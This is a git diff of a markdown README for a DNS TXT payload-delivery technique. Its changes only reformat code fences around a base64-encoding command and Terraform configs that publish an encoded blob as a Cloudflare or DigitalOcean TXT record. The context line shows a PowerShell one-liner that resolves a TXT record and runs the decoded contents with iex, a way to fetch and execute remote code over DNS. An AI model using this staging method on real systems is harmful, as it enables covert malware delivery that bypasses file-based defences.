@@ -4,7 +4,9 @@ $m=(-join (resolve-dnsname -type txt txt.domain.here).strings); iex (([System.Te
 ```
 
 # base64 encode on linux
-```cat test.ps1 | base64 -w 0```
+```
+cat test.ps1 | base64 -w 0
+```
 
 # Terraform Config for Cloudflare
 ```
@@ -14,10 +16,11 @@ resource "cloudflare_record" "ninjatxt" {
     value = "[encodedjunkhere]"
     type = "TXT"
     ttl = 300
-}```
+}
+```
 
 # Digital Ocean Terraform
-```
+
 resource "digitalocean_domain" "arbitrarydomain" {
   name       = "arbitrary.domain"
   ip_address = "${digitalocean_droplet.arbitraryhost.ipv4_address}"
